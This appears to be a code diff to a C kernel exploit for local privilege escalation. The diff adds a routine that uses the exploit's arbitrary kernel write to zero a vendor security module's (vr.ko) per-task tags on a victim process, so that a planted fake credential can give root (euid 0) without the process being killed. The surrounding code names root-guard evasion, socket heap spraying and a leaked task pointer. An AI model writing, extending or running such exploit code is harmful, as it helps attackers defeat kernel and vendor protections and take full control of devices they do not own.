@@ -61,6 +61,7 @@
 #include "kbuilds.h"
 #include "profile_fields.h"
 #include "support/cpu_pin.h"
+#include "vrko/vrko_tag.h"
 
 #define TR "/sys/kernel/tracing"
 /* The compiled victim preference, used only when the platform exposes no
@@ -262,6 +263,8 @@ static unsigned long long g_slide;
 static int g_held;
 static int g_fake_stage;
 static unsigned long long g_child_task;
+/* The vr.ko tag-clear choice (--vr-tag-clear, else GHOSTLOCK_VRKO_TAG_CLEAR). */
+static int g_vrko_mode = VRKO_MODE_AUTO;
 static unsigned g_t_page_alloc, g_t_page_free;
 
 /* --- spin wake (vendor root-guard evasion) ---------------------------------
@@ -1881,6 +1884,48 @@ static int stage_write(unsigned long long target, int mode,
     return -1;
 }
 
+/* --- vr.ko per-task tag clear (shared policy, src/core/vrko) -----------------
+ * The module's cred hook evaluates only an untagged task, so the victim must
+ * be untagged before any credential write: without this the plant lands and
+ * the child dies at its next syscall return with euid or fsuid 0 (measured
+ * E1, qemu-timer/excerpts). Both endgames clear here, through the plant. */
+static int vrko_stage_write_zero(void *ctx, unsigned long long addr, const char *what)
+{
+    return stage_write(addr, 0, what, (unsigned char *)ctx, NULL) == 0 ? 0 : -1;
+}
+
+static int vrko_clear_child(unsigned char *raw, const char *release)
+{
+    struct vrko_probe probe;
+    struct vrko_decision dec;
+    struct vrko_targets targets;
+    int st;
+
+    memset(&probe, 0, sizeof(probe));
+    vrko_probe_modules(&probe);
+    dec = vrko_decide(g_vrko_mode, vrko_major_from_release(release), &probe);
+    logf("[+] vr.ko tag clear: mode=%s recommended=%d effective=%d kernel_major=%d probe=%d reason=%s\n",
+         vrko_mode_name(g_vrko_mode), dec.recommended, dec.clear, dec.major,
+         probe.present, dec.reason);
+    if (!dec.clear)
+        return 0;
+    if (g_vrko_mode == VRKO_MODE_ON && !dec.recommended)
+        logf("[!] vr.ko tag clear: the user choice forces the writes (recommended=0)\n");
+    if (!g_child_task) {
+        logf("[-] vr.ko tag clear: child task not leaked\n");
+        return -1;
+    }
+    vrko_plan(g_child_task, &targets);
+    st = vrko_clear(&targets, vrko_stage_write_zero, raw);
+    if (st == VRKO_CLEAR_OK) {
+        logf("[+] vr.ko tags cleared (task=%#llx)\n", g_child_task);
+        return 0;
+    }
+    logf("[-] vr.ko tag clear failed (phase=%s)\n",
+         st == VRKO_CLEAR_FLAGS_FAILED ? "flags" : "tagB");
+    return -1;
+}
+
 #define SPRAY_THREADS 8
 #define SPRAY_SOCKS 2048
 #define SPRAY_PRE 2000
@@ -3337,6 +3382,7 @@ int main(int argc, char **argv)
     int have_profile = 0;
     int argi = 1;
     const char *profile_path = NULL;
+    const char *vr_tag_clear = NULL;
     const char *mode;
 
     setvbuf(stdout, NULL, _IONBF, 0);
@@ -3364,8 +3410,25 @@ int main(int argc, char **argv)
             argi += 2;
             continue;
         }
+        if (!strcmp(argv[argi], "--vr-tag-clear") && argi + 1 < argc)
+        {
+            vr_tag_clear = argv[argi + 1];
+            argi += 2;
+            continue;
+        }
+        if (!strncmp(argv[argi], "--vr-tag-clear=", 15))
+        {
+            vr_tag_clear = argv[argi] + 15;
+            argi++;
+            continue;
+        }
         break;
     }
+    /* One preference feeds both binaries: the app passes the flag, a CLI run
+     * can use the same environment variable the native reads. */
+    if (!vr_tag_clear)
+        vr_tag_clear = getenv("GHOSTLOCK_VRKO_TAG_CLEAR");
+    g_vrko_mode = vrko_mode_parse(vr_tag_clear);
     mode = argi < argc ? argv[argi] : "";
     {
         const char *sw = getenv("TIMER_SPIN_WAKE");
@@ -3531,6 +3594,11 @@ int main(int argc, char **argv)
     if (!g_fake_stage)
     {
         struct plant_res r;
+
+        /* Untag the victim before its first credential write. Fail closed:
+         * parking without the go byte leaves the child paused. */
+        if (vrko_clear_child(raw, release))
+            park_forever("vr.ko tag clear failed");
         memset(&r, 0, sizeof(r));
         for (int a = 0; a < 3 && !r.ok; a++)
         {
@@ -3546,6 +3614,10 @@ int main(int argc, char **argv)
 
         if (!g_child_task)
             park_forever("child task not leaked");
+        /* Before the pointer write: with the fake cred in place the child's
+         * first report syscall returns euid 0 and a tagged task is killed. */
+        if (vrko_clear_child(raw, release))
+            park_forever("vr.ko tag clear failed");
         memset(&fc, 0, sizeof(fc));
         /*
          * The self-parent erase takes the RB_EMPTY_NODE WARN; the target
